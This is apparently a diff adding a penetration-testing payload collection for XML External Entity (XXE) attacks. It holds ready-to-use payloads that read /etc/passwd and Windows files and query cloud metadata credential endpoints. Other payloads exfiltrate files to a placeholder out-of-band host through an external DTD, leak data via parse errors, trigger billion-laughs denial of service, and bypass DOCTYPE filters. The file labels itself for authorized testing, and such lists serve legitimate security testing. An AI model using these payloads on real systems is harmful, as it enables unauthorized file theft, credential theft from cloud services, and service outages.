@@ -1,0 +1,108 @@
+# XXE (XML External Entity) Payloads
+# In-band → error-based → blind OOB → file read → SSRF → RCE
+# Authorized targets only. Blind variants need an OOB listener (interactsh/Collaborator).
+#
+# WHERE XML REACHES THE PARSER (test all of these):
+#   - Content-Type: application/xml  text/xml  application/*+xml  (SOAP, SAML)
+#   - File uploads parsed as XML: .xml .docx .xlsx .pptx .svg .pdf .gpx .kml .plist .rss .xsd .wsdl
+#   - Flip Content-Type on a JSON endpoint from application/json to application/xml
+#   - SAML Responses (base64 in SAMLResponse), RSS/Atom importers, sitemap/XML parsers
+
+# ── 0. Baseline / does it parse XML at all ────────────────────────────────────
+<?xml version="1.0" encoding="UTF-8"?>
+<foo>test</foo>
+# internal entity (proves DTD processing without external access)
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY x "INJECTED">]><foo>&x;</foo>
+
+# ── 1. Classic in-band file read ──────────────────────────────────────────────
+<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<foo>&xxe;</foo>
+
+<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>
+<foo>&xxe;</foo>
+
+# Inject into an existing field (reflect the entity where the app echoes a value)
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<userInfo><firstName>&xxe;</firstName><lastName>test</lastName></userInfo>
+
+# ── 2. PHP wrapper (base64 — reads files with newlines/special chars) ─────────
+<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>
+<foo>&xxe;</foo>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/read=convert.base64-encode/resource=index.php">]>
+
+# ── 3. SSRF via XXE (internal services + cloud metadata) ──────────────────────
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">]>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://localhost:8080/">]>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://metadata.google.internal/computeMetadata/v1/">]>
+# (cloud metadata via XXE often fails on required headers — prefer gopher/http SSRF)
+
+# ── 4. Blind OOB (no reflection) — external DTD exfiltration ──────────────────
+# The request body:
+<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://YOUR.interactsh.com/evil.dtd"> %xxe;]>
+<foo>bar</foo>
+# evil.dtd hosted on your server (file exfil via parameter entities):
+#   <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+#   <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://YOUR.interactsh.com/?x=%file;'>">
+#   %eval;
+#   %exfil;
+
+# ── 5. Error-based blind (exfil via parse error message) ──────────────────────
+# evil.dtd:
+#   <!ENTITY % file SYSTEM "file:///etc/passwd">
+#   <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
+#   %eval;
+#   %error;
+# File contents leak inside the "file not found" error.
+
+# ── 6. Local DTD reuse (parameter entities blocked but a local .dtd exists) ───
+# Reuse an on-disk DTD to smuggle a parameter entity (GNOME/docbook example):
+<?xml version="1.0" ?>
+<!DOCTYPE foo [
+  <!ENTITY % local_dtd SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
+  <!ENTITY % ISOamso '
+    <!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+    <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">
+    &#x25;eval; &#x25;error;
+  '>
+  %local_dtd;
+]>
+<foo>x</foo>
+# Common local DTDs: /usr/share/yelp/dtd/docbookx.dtd (Linux),
+#   C:\Windows\System32\wbem\xml\cim20.dtd (Windows), /usr/share/xml/fontconfig/fonts.dtd
+
+# ── 7. Billion laughs / entity expansion (DoS — report only if in scope) ──────
+<?xml version="1.0"?>
+<!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+]>
+<lolz>&lol3;</lolz>
+
+# ── 8. SVG upload XXE (image parsers) ─────────────────────────────────────────
+# (see xxe/svg_xxe.svg) — file read via <image> or entity in an uploaded SVG
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+<svg xmlns="http://www.w3.org/2000/svg"><text x="10" y="20">&xxe;</text></svg>
+
+# ── 9. Office OOXML (.docx/.xlsx/.pptx) XXE ───────────────────────────────────
+# OOXML is a zip of XML parts. Inject a DTD into word/document.xml (or [Content_Types].xml),
+# re-zip, upload. See xxe/docx_xxe.py helper.
+
+# ── 10. SOAP XXE ──────────────────────────────────────────────────────────────
+<?xml version="1.0"?>
+<!DOCTYPE soap [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<soap:Body xmlns:soap="http://www.w3.org/2003/05/soap-envelope"><foo>&xxe;</foo></soap:Body>
+
+# ── 11. XInclude (no DOCTYPE allowed — inject into a sub-element) ──────────────
+<foo xmlns:xi="http://www.w3.org/2001/XInclude">
+  <xi:include parse="text" href="file:///etc/passwd"/>
+</foo>
+
+# ── 12. UTF-7 / encoding bypass (DOCTYPE keyword filtered) ────────────────────
+# Send the body as UTF-16 or UTF-7 with <?xml ... encoding="UTF-7"?> to dodge
+# naive string filters that only match ASCII "<!DOCTYPE".
